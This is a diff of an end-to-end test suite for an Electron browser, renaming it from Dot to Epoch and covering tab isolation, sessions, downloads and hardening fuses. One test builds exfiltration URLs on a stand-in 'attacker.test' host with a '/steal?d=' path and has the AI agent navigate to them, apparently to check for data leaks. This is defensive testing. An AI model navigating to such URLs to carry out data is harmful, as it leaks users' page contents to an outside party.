@@ -8,7 +8,7 @@ const os = require('node:os');
 const path = require('node:path');
 const http = require('node:http');
 const https = require('node:https');
-// Dot's main-process fetch is Chromium's (ARCHITECTURE.md 55), which keeps sockets alive: a fixture server's close()
+// Epoch's main-process fetch is Chromium's (ARCHITECTURE.md 55), which keeps sockets alive: a fixture server's close()
 // would wait on them forever, so every test server drops its open connections when it closes.
 for (const S of [http.Server, https.Server]) { const close = S.prototype.close; S.prototype.close = function (cb) { try { this.closeAllConnections(); } catch {} return close.call(this, cb); }; }
 const net = require('node:net');
@@ -235,7 +235,7 @@ async function main() {
   check('will-navigate blocks outside file', web.getURL().startsWith(BASE), web.getURL());
   check('tab has no node', await web.executeJavaScript(`typeof require==='undefined' && typeof process==='undefined' && typeof window.dot==='undefined'`));
   const ua = await web.executeJavaScript('navigator.userAgent');
-  check('web tabs present a plain Chrome user agent (no Electron or app token)', /Chrome\/[\d.]+ Safari\/[\d.]+$/.test(ua) && !/Electron|dot-browser|Dot\//.test(ua), ua);
+  check('web tabs present a plain Chrome user agent (no Electron or app token)', /Chrome\/[\d.]+ Safari\/[\d.]+$/.test(ua) && !/Electron|epoch-browser|Epoch(?: Browser)?\//.test(ua), ua);
   // pop-ups: only right after a click or key press in the page (one tab each), and they keep window.opener
   const clickIn = async wc => { for (const type of ['mouseDown', 'mouseUp']) wc.sendInputEvent({ type, x: 5, y: 5, button: 'left', clickCount: 1 }); await sleep(150); };
   const lastTab = () => tabs.list().tabs.at(-1);
@@ -354,7 +354,7 @@ async function main() {
     return { id: t.id, out, asked: (await S('__acks')).slice(a0), got, stolen: got.filter(x => x.url.startsWith('/steal')), sent: sent.join('\n') };
   };
   const LONG = 'tangerine-'.repeat(25), stealAt = d => `http://attacker.test:${PORT}/steal?d=${d}`;
-  let hp = await hop([{ tool: 'read_page' }, { tool: 'navigate', input: { url: 'dot://home' } },
+  let hp = await hop([{ tool: 'read_page' }, { tool: 'navigate', input: { url: 'epoch://home' } },
     { tool: 'navigate', input: { url: require('node:url').pathToFileURL(APP + '/package.json').href } },
     { tool: 'navigate', input: { url: 'http://victim.test:1/' } }, { tool: 'navigate', input: { url: stealAt('tangerine') }, before: () => sleep(800) },
     { tool: 'navigate', input: { url: stealAt(LONG) } }]);
@@ -442,8 +442,8 @@ async function main() {
   const K = async js => { const x = await S(js); keyResults.push(x); return x; };
   // the settings page is open during the key checks: it must never hold the key (14.7)
   r = await S(`dot.settings.open()`); const setId = r.id;
-  check('settings:open gives a dot://settings tab', r.ok && !!await until(() => {
-    const t = tabs.list().tabs.find(x => x.id === setId); return t && t.url === 'dot://settings' && t.internal === 'settings' && t.title === 'Settings';
+  check('settings:open gives a epoch://settings tab', r.ok && !!await until(() => {
+    const t = tabs.list().tabs.find(x => x.id === setId); return t && t.url === 'epoch://settings' && t.internal === 'settings' && t.title === 'Settings';
   }), r);
   const SW = tabs.wcOf(setId);
   check('settings page gets dotInternal', await until(() => SW.executeJavaScript(`typeof dotInternal === 'object' && !!document.querySelector('#keyState')`)));
@@ -484,7 +484,7 @@ async function main() {
   const tabSession = require(APP + '/session.js');
   const sdir = fs.mkdtempSync(path.join(os.tmpdir(), 'dot-e2e-session-')), sfile = path.join(sdir, 'session.json');
   try {
-    tabSession.save(sdir, { activeId: 2, tabs: [{ id: 1, url: 'dot://home' }, { id: 2, url: BASE + '/' }] });
+    tabSession.save(sdir, { activeId: 2, tabs: [{ id: 1, url: 'epoch://home' }, { id: 2, url: BASE + '/' }] });
     check('session round trip', JSON.stringify(tabSession.load(sdir)) === JSON.stringify([{ url: BASE + '/', active: true }]));
     fs.writeFileSync(sfile, '{"v":1,"tabs":[');
     check('corrupt session gives []', tabSession.load(sdir).length === 0);
@@ -730,7 +730,7 @@ async function main() {
       && fs.readFileSync(path.join(dlDir, name), 'utf8') === 'dot report\n');
   }
   let qx = ''; try { qx = require('node:child_process').execFileSync('/usr/bin/xattr', ['-p', 'com.apple.quarantine', path.join(dlDir, 'report.txt')], { encoding: 'utf8' }); } catch {}
-  check('a saved download carries the macOS quarantine flag (Gatekeeper checks it)', /^0083;[0-9a-f]+;Dot;/.test(qx), qx);
+  check('a saved download carries the macOS quarantine flag (Gatekeeper checks it)', /^0083;[0-9a-f]+;Epoch;/.test(qx), qx);
   r = await S(`dot.downloads.list()`);
   check('downloads:list newest first, no paths', r.ok && r.items.length === 2 && r.items[0].filename === 'report (1).txt' && r.items[0].state === 'completed'
     && r.items[0].host === '127.0.0.1' && !JSON.stringify(r.items).includes(dlDir), r.items);
@@ -937,7 +937,7 @@ async function main() {
 
   }; // end of core
 
-  // outside agents: the real bridge (bin/dot-mcp.js) <-> the socket <-> a test-mode Dot: approve, ghost tools, login, revoke
+  // outside agents: the real bridge (bin/epoch-mcp.js) <-> the socket <-> a test-mode Epoch: approve, ghost tools, login, revoke
   INLINE.mcp = async () => {
   const mcp = await child(['mcp-server.js'], {}, 100000);
   let mcpOut = null; try { mcpOut = JSON.parse(mcp.out.trim().split('\n').pop()); } catch {}
@@ -951,14 +951,14 @@ async function main() {
   let P = null; try { P = JSON.parse(pp.out); } catch {}
   check('paths resolve in packaged mode', !!P && P.PACKAGED === true && !!P.rp && P.HOME_FILE === path.join(P.rp, 'site', 'road.html')
     && P.SETTINGS_FILE === path.join(APP, 'pages', 'settings.html') && P.BLOCKLIST_FILE === path.join(APP, 'data', 'blocklist.txt'), P || pp.err.slice(-300));
-  const built = path.join(APP, 'dist', process.arch === 'arm64' ? 'mac-arm64' : 'mac', 'Dot.app', 'Contents', 'MacOS', 'Dot');
-  // pass 4.5: the packaged Dot.app is never launched by a test (owner's rule: it would run under the real account); only its fuses are read.
+  const built = path.join(APP, 'dist', process.arch === 'arm64' ? 'mac-arm64' : 'mac', 'Epoch Browser.app', 'Contents', 'MacOS', 'Epoch Browser');
+  // pass 4.5: the packaged Epoch Browser.app is never launched by a test (owner's rule: it would run under the real account); only its fuses are read.
   if (fs.existsSync(built)) {
     // RunAsNode off, cookie encryption on, NODE_OPTIONS off, --inspect off, asar integrity on, app only from the asar. The
     // file:// extra rights stay on: without them the bar, settings and error pages cannot load from inside app.asar.
     const wire = await require('@electron/fuses').getCurrentFuseWire(path.dirname(path.dirname(path.dirname(built)))).catch(e => ({ error: e.message }));
     const want = { 0: 48, 1: 49, 2: 48, 3: 48, 4: 49, 5: 49 }; // 48 = off, 49 = on
-    check('the built Dot.app has the hardening fuses', Object.entries(want).every(([k, v]) => wire[k] === v), wire);
+    check('the built Epoch Browser.app has the hardening fuses', Object.entries(want).every(([k, v]) => wire[k] === v), wire);
   }
   };
 
@@ -990,7 +990,7 @@ async function main() {
       check('C1 open-url uses the first matching rule and target space', !!await until(() => m.resourceTabs().find(t => !before.has(t.id) && t.space === WORK && t.url === routeUrl.href)));
       made.push(...m.resourceTabs().filter(t => !before.has(t.id)).map(t => t.id));
       const secondBefore = new Set(m.resourceTabs().map(t => t.id));
-      app.emit('second-instance', {}, ['Dot', '--profile=' + P0.id, routeUrl.href], APP);
+      app.emit('second-instance', {}, ['Epoch', '--profile=' + P0.id, routeUrl.href], APP);
       check('C1 second-instance URLs use the same router', !!await until(() => m.resourceTabs().find(t => !secondBefore.has(t.id) && !t.homeItem && t.space === WORK && t.url === routeUrl.href)));
       made.push(...m.resourceTabs().filter(t => !before.has(t.id) && !made.includes(t.id)).map(t => t.id));
       const set = m.openSettings(); made.push(set); const sw = m.wcOf(set);
@@ -1112,11 +1112,11 @@ async function main() {
   let back = null; try { back = JSON.parse(relaunch.out.trim().split('\n').pop()); } catch {}
   const urls = s => back?.spaces?.[s] && back.spaces[s].map(t => t.url), act = s => back?.spaces?.[s] && (back.spaces[s].find(t => t.active) || {}).url;
   check('relaunch (--profile=default) opens that profile', !!back && back.profile === 'default' && back.windows === 1, back);
-  check('relaunch restores both spaces in order', JSON.stringify(urls('home')) === JSON.stringify(['dot://home', BASE + '/', BASE + '/next'])
-    && JSON.stringify(urls(WORK)) === JSON.stringify(['dot://home', BASE + '/?work']), back || relaunch.err.slice(-400));
+  check('relaunch restores both spaces in order', JSON.stringify(urls('home')) === JSON.stringify(['epoch://home', BASE + '/', BASE + '/next'])
+    && JSON.stringify(urls(WORK)) === JSON.stringify(['epoch://home', BASE + '/?work']), back || relaunch.err.slice(-400));
   check('relaunch restores the active tabs and the current space', act('home') === BASE + '/' && act(WORK) === BASE + '/?work' && back.current === WORK, back);
   check('relaunch keeps the zoom per host', !!back && back.spaces.home[1].zoom === 110 && back.spaces.home[2].zoom === 110, back && back.spaces.home);
-  check('relaunch leaves other spaces lazy and starts only the current space’s active website', !!back?.spaces && JSON.stringify(back.spaces.home.map(t => t.started)) === '[false,false,false]' && JSON.stringify(back.spaces[WORK].filter(t => t.url !== 'dot://home').map(t => t.started)) === '[true]', back && back.spaces);
+  check('relaunch leaves other spaces lazy and starts only the current space’s active website', !!back?.spaces && JSON.stringify(back.spaces.home.map(t => t.started)) === '[false,false,false]' && JSON.stringify(back.spaces[WORK].filter(t => t.url !== 'epoch://home').map(t => t.started)) === '[true]', back && back.spaces);
   const restoredPages = back && Object.values(back.spaces).flat().filter(t => t.url.startsWith(BASE));
   check('restored tabs show page content without a manual reload', restoredPages?.length === 3 && restoredPages.every(t => t.hasContent), restoredPages);
   check('a damaged filter-list cache falls back to the shipped lists', hadCache && !!back && back.blocker === 'shipped', back && back.blocker);
@@ -1126,7 +1126,7 @@ async function main() {
     const rb = await child(['e2e.js', '--relaunch-probe', '--profile=' + PB.id], { DOT_TEST_USER_DATA: userData }, 60000);
     let bb = null; try { bb = JSON.parse(rb.out.trim().split('\n').pop()); } catch {}
     check('--profile=<id> opens the second profile with its own tabs restored', !!bb && bb.profile === PB.id && bb.windows === 1
-      && JSON.stringify(bb.spaces.home && bb.spaces.home.map(t => t.url)) === JSON.stringify(['dot://home', BASE + '/?iso-b', BASE + '/next?split-fixture']), bb || rb.err.slice(-400));
+      && JSON.stringify(bb.spaces.home && bb.spaces.home.map(t => t.url)) === JSON.stringify(['epoch://home', BASE + '/?iso-b', BASE + '/next?split-fixture']), bb || rb.err.slice(-400));
     // pass D1 (25.5): test/e2eD1.js paired these two tabs at 40/60 before the window closed
     check('a split survives a relaunch, ratio and sides kept', !!bb && JSON.stringify(bb.spaces.home && bb.spaces.home.filter(t => t.split).map(t => [t.split.side, t.split.ratio])) === '[["left",0.4],["right",0.4]]', bb && bb.spaces.home);
   }
